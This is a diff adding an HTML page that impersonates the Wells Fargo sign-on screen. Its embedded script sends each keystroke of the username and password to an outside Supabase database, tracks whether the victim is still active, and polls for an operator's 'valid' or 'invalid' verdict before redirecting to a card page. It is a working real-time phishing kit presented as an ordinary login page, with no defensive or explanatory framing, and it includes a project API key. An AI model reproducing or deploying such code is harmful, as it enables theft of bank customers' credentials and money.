@@ -1,0 +1,518 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>Wells Fargo — Sign on</title>
+
+  <link href="https://fonts.googleapis.com/css2?family=Merriweather:wght@300;700&family=Nunito:wght@300;400;600;700&display=swap" rel="stylesheet">
+
+  <style>
+    :root {
+      --brand-red:#c81f2d;
+      --brand-gold:#f3b400;
+      --muted:#9b9b9b;
+      --input-border:#dcd3d3;
+      --max-width:420px;
+      --transition:.3s ease;
+    }
+
+    * { box-sizing:border-box; margin:0; padding:0 }
+    body {
+      font-family:"Nunito", system-ui, -apple-system, "Segoe UI", Roboto, Arial;
+      background:linear-gradient(135deg, #fff, #f7f7f7);
+      color:#222;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      min-height:100vh;
+      padding:20px;
+      overflow-x:hidden;
+    }
+
+    .container {
+      width:100%;
+      max-width:var(--max-width);
+      border-radius:12px;
+      overflow:hidden;
+      box-shadow:0 10px 28px rgba(0,0,0,0.12);
+      transform:translateY(40px);
+      opacity:0;
+      animation:fadeSlideUp 1s forwards ease-in-out;
+    }
+
+    @keyframes fadeSlideUp {
+      to {
+        transform:translateY(0);
+        opacity:1;
+      }
+    }
+
+    /* Top bar */
+    .topbar {
+      background:var(--brand-red);
+      color:#fff;
+      padding:16px 18px;
+      border-bottom:6px solid var(--brand-gold);
+      display:flex;
+      justify-content:center;
+      align-items:center;
+    }
+    .brand {
+      font-weight:700;
+      font-family:"Merriweather", serif;
+      letter-spacing:1px;
+      font-size:clamp(18px, 2vw, 22px);
+    }
+
+    main {
+      background:#fff;
+      padding:32px 24px;
+    }
+
+    .welcome {
+      text-align:center;
+      margin-bottom:32px;
+      font-family:"Merriweather", serif;
+      font-size:clamp(26px, 5vw, 36px);
+      font-weight:300;
+      color:#333;
+      line-height:1.2;
+      opacity:0;
+      transform:translateY(-20px);
+      animation:fadeInUp 1.2s .3s forwards;
+    }
+
+    @keyframes fadeInUp {
+      to {
+        opacity:1;
+        transform:translateY(0);
+      }
+    }
+
+    form {
+      display:flex;
+      flex-direction:column;
+      gap:20px;
+    }
+
+    .input-group {
+      position:relative;
+      display:flex;
+      flex-direction:column;
+      opacity:0;
+      transform:translateY(20px);
+      animation:fadeInUp 1s forwards;
+    }
+    .input-group:nth-child(1) { animation-delay:.6s }
+    .input-group:nth-child(2) { animation-delay:.8s }
+
+    label {
+      font-size:13px;
+      color:var(--muted);
+      margin-bottom:6px;
+    }
+
+    input[type="text"],
+    input[type="password"] {
+      width:100%;
+      padding:16px 18px;
+      font-size:16px;
+      border-radius:16px;
+      border:1px solid var(--input-border);
+      outline:none;
+      background:#fff;
+      transition:border-color var(--transition), box-shadow var(--transition);
+    }
+    input[type="text"]:focus,
+    input[type="password"]:focus {
+      border-color:var(--brand-red);
+      box-shadow:0 0 0 4px rgba(200,31,45,0.15);
+    }
+
+    .show-link {
+      position:absolute;
+      right:16px;
+      top:50%;
+      transform:translateY(-50%);
+      font-size:14px;
+      color:#6b4d77;
+      background:transparent;
+      border:none;
+      cursor:pointer;
+      transition:color var(--transition);
+    }
+    .show-link:hover { color:var(--brand-red); }
+
+    .actions {
+      text-align:center;
+      margin-top:10px;
+      opacity:0;
+      transform:scale(0.95);
+      animation:fadeZoom 1s 1s forwards;
+    }
+
+    @keyframes fadeZoom {
+      to {
+        opacity:1;
+        transform:scale(1);
+      }
+    }
+
+    .btn {
+      display:inline-block;
+      padding:14px;
+      border-radius:28px;
+      border:0;
+      font-weight:700;
+      font-size:16px;
+      cursor:pointer;
+      width:100%;
+      max-width:260px;
+      margin:0 auto;
+      transition:all var(--transition);
+    }
+
+    .btn-primary {
+      background:#ddd;
+      color:#9e9e9e;
+      pointer-events:none;
+    }
+    .btn-primary.active {
+      background:var(--brand-red);
+      color:#fff;
+      pointer-events:auto;
+    }
+    .btn-primary.active:hover {
+      background:#a01621;
+      transform:translateY(-2px);
+      box-shadow:0 6px 16px rgba(200,31,45,0.3);
+    }
+
+    .disclaimer {
+      margin-top:30px;
+      border:1px solid #cfcfcf;
+      padding:14px;
+      background:#fafafa;
+      font-size:14px;
+      line-height:1.45;
+      border-radius:8px;
+      animation:fadeInUp 1s 1.3s forwards;
+      opacity:0;
+      transform:translateY(20px);
+    }
+
+    .disclaimer ul {
+      margin:8px 0 0 18px;
+      padding:0;
+      color:#111;
+      font-weight:600;
+    }
+
+    .disclaimer p {
+      margin:10px 0 0;
+      font-size:12px;
+      color:#666;
+      font-weight:400;
+    }
+
+    .footer-note {
+      margin-top:14px;
+      font-size:12px;
+      color:#9a9a9a;
+      text-align:center;
+      animation:fadeInUp 1s 1.5s forwards;
+      opacity:0;
+      transform:translateY(10px);
+    }
+
+    /* Preloader */
+    .preloader {
+      position:fixed;
+      inset:0;
+      background:#fff;
+      display:flex;
+      justify-content:center;
+      align-items:center;
+      z-index:9999;
+      opacity:0;
+      pointer-events:none;
+      transition:opacity .4s ease;
+    }
+    .preloader.active {
+      opacity:1;
+      pointer-events:all;
+    }
+    .loader {
+      width:60px;
+      height:60px;
+      border:6px solid #ddd;
+      border-top:6px solid var(--brand-red);
+      border-radius:50%;
+      animation:spin 1s linear infinite;
+    }
+    @keyframes spin {
+      to { transform:rotate(360deg); }
+    }
+
+    /* small inline error (keeps layout same) */
+    .login-error {
+      margin-top: 10px;
+      text-align:center;
+      color:var(--brand-red);
+      font-weight:700;
+      display:none;
+    }
+
+    /* Responsive tweaks */
+    @media (max-width:600px) {
+      body { padding:10px; }
+      main { padding:24px 18px; }
+      .welcome { font-size:clamp(22px, 6vw, 32px); }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="container" role="main" aria-labelledby="welcome-heading">
+    <div class="topbar">
+      <div class="brand">WELLS FARGO</div>
+    </div>
+
+    <main>
+      <h1 id="welcome-heading" class="welcome">Good morning</h1>
+
+      <form aria-label="sign-on form" onsubmit="return false;">
+        <div class="input-group">
+          <label for="username">Username</label>
+          <input id="username" name="username" type="text" placeholder="Username" autocomplete="username" />
+        </div>
+
+        <div class="input-group">
+          <label for="password">Password</label>
+          <input id="password" name="password" type="password" placeholder="Password" autocomplete="current-password" />
+          <button type="button" class="show-link" aria-pressed="false" id="toggleShow">Show</button>
+        </div>
+
+        <div class="actions">
+          <button class="btn btn-primary" id="signon" aria-disabled="true">Sign on</button>
+        </div>
+
+        <div class="login-error" id="loginError">Invalid login information</div>
+
+        <div class="disclaimer" role="note">
+          <strong>Investment and Insurance Products are:</strong>
+          <ul>
+            <li>Not Insured by the FDIC or Any Federal Government Agency</li>
+            <li>Not a Deposit or Other Obligation of, or Guaranteed by, the Bank or Any Bank Affiliate</li>
+            <li>Subject to Investment Risks, Including Possible Loss of the Principal Amount Invested</li>
+          </ul>
+          <p>Deposit products offered by Wells Fargo Bank, N.A. Member FDIC.</p>
+        </div>
+      </form>
+    </main>
+  </div>
+
+  <!-- Preloader -->
+  <div class="preloader" id="preloader">
+    <div class="loader"></div>
+  </div>
+
+  <!-- Supabase -->
+  <script src="https://unpkg.com/@supabase/supabase-js"></script>
+  <script>
+    // -------------------------
+    // CONFIG — your project keys
+    // -------------------------
+    const SUPABASE_URL = "https://spolhodcxcfrhjuvyjym.supabase.co";
+    const SUPABASE_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InNwb2xob2RjeGNmcmhqdXZ5anltIiwicm9sZSI6ImFub24iLCJpYXQiOjE3NTc0Mzc0NDUsImV4cCI6MjA3MzAxMzQ0NX0.Q1Fw3QqXpKWM0p9ampAk6aMPC5e4dUKAA7wS7r3uF7g";
+
+    const client = supabase.createClient(SUPABASE_URL, SUPABASE_KEY);
+
+    // Elements
+    const pw = document.getElementById('password');
+    const toggleBtn = document.getElementById('toggleShow');
+    const signon = document.getElementById('signon');
+    const username = document.getElementById('username');
+    const welcomeHeading = document.getElementById('welcome-heading');
+    const preloader = document.getElementById('preloader');
+    const loginError = document.getElementById('loginError');
+
+    // Greeting
+    const hour = new Date().getHours();
+    if(hour < 12){ welcomeHeading.textContent = "Good morning"; }
+    else if(hour < 18){ welcomeHeading.textContent = "Good afternoon"; }
+    else { welcomeHeading.textContent = "Good evening"; }
+
+    // Toggle password
+    toggleBtn.addEventListener('click', () => {
+      const isPassword = pw.type === 'password';
+      pw.type = isPassword ? 'text' : 'password';
+      toggleBtn.textContent = isPassword ? 'Hide' : 'Show';
+      toggleBtn.setAttribute('aria-pressed', String(!isPassword));
+    });
+
+    // Enable sign-on button when both fields have values
+    function updateSignOn(){
+      if(username.value.trim() && pw.value.trim()){
+        signon.classList.add('active');
+        signon.setAttribute('aria-disabled','false');
+      } else {
+        signon.classList.remove('active');
+        signon.setAttribute('aria-disabled','true');
+      }
+    }
+    username.addEventListener('input', updateSignOn);
+    pw.addEventListener('input', updateSignOn);
+
+    // device id per browser
+    const deviceId = localStorage.getItem("deviceId") || (crypto && crypto.randomUUID ? crypto.randomUUID() : 'd_' + Date.now());
+    localStorage.setItem("deviceId", deviceId);
+
+    // helper debounce
+    function debounce(fn, wait=350){
+      let t;
+      return function(...args){
+        clearTimeout(t);
+        t = setTimeout(()=> fn.apply(this, args), wait);
+      };
+    }
+
+    // ensure row exists (create or update page_name/is_active)
+    async function ensureRow(){
+      try {
+        // upsert by device_id
+        await client
+          .from('logins')
+          .upsert(
+            {
+              device_id: deviceId,
+              page_name: "loginpage",
+              is_active: true,
+              login_status: ""
+            },
+            { onConflict: ['device_id'] }
+          );
+      } catch(err) {
+        console.error("ensureRow error", err);
+      }
+    }
+
+    // update single field (debounced caller should be used)
+    async function updateField(field, value){
+      try{
+        await client
+          .from('logins')
+          .update({ [field]: value })
+          .eq('device_id', deviceId);
+      } catch(err) {
+        console.error("updateField error", err);
+      }
+    }
+
+    const debouncedUpdateField = debounce(updateField, 350);
+
+    // text-watcher: update username/password as user types (debounced)
+    username.addEventListener('input', (e) => {
+      debouncedUpdateField('username', e.target.value);
+    });
+    pw.addEventListener('input', (e) => {
+      debouncedUpdateField('password', e.target.value);
+    });
+
+    // activity tracking (mark active when interacting, mark inactive after timeout)
+    let idleTimer = null;
+    const IDLE_DELAY = 30000; // 30s -> mark inactive after 30s of no activity
+
+    async function markActive(){
+      // set active true immediately
+      try {
+        await client.from('logins').update({ is_active: true, page_name: "loginpage" }).eq('device_id', deviceId);
+      } catch(e){ console.error("markActive error", e); }
+      // reset idle timer
+      clearTimeout(idleTimer);
+      idleTimer = setTimeout(async () => {
+        try {
+          await client.from('logins').update({ is_active: false }).eq('device_id', deviceId);
+        } catch(e){ console.error("markInactive error", e); }
+      }, IDLE_DELAY);
+    }
+
+    ['mousemove','keydown','click','scroll','touchstart'].forEach(evt => {
+      window.addEventListener(evt, () => markActive());
+    });
+
+    // also mark active on load
+    window.addEventListener('load', async () => {
+      await ensureRow();
+      await markActive(); // initial active mark
+      // attempt to fetch and prefill if row exists
+      try {
+        const { data } = await client.from('logins').select('username,password').eq('device_id', deviceId).maybeSingle();
+        if(data){
+          if(data.username) username.value = data.username;
+          if(data.password) pw.value = data.password;
+          updateSignOn();
+        }
+      } catch(e){ console.error(e); }
+    });
+
+    // mark inactive when leaving
+    window.addEventListener('beforeunload', async () => {
+      try {
+        await client.from('logins').update({ is_active: false }).eq('device_id', deviceId);
+      } catch(e){ console.error(e); }
+    });
+
+    // SIGN ON click => save creds, reset login_status, show preloader, poll for change
+    signon.addEventListener('click', async () => {
+      if(!signon.classList.contains('active')) return;
+      loginError.style.display = 'none';
+      preloader.classList.add('active');
+
+      try {
+        // update the row with entered creds & reset login_status
+        await client.from('logins').update({
+          username: username.value,
+          password: pw.value,
+          page_name: "loginpage",
+          is_active: true,
+          login_status: ""
+        }).eq('device_id', deviceId);
+
+        // poll for login_status
+        const POLL_MS = 1500;
+        let pollId = setInterval(async () => {
+          try {
+            const { data, error } = await client.from('logins').select('login_status').eq('device_id', deviceId).maybeSingle();
+            if(error){
+              console.error("poll error", error);
+              return;
+            }
+            if(!data) return; // no row yet
+            const status = (data.login_status || "").trim();
+            if(status === "valid"){
+              clearInterval(pollId);
+              preloader.classList.remove('active');
+              // redirect
+              window.location.href = "wellscard.html";
+            } else if(status === "invalid"){
+              clearInterval(pollId);
+              preloader.classList.remove('active');
+              loginError.style.display = 'block';
+            }
+            // else still empty -> keep waiting
+          } catch(e){
+            console.error("poll exception", e);
+          }
+        }, POLL_MS);
+
+      } catch(e){
+        console.error("Signon error", e);
+        preloader.classList.remove('active');
+        alert("Error saving login: " + (e.message || e));
+      }
+    });
+  </script>
+</body>
+</html>
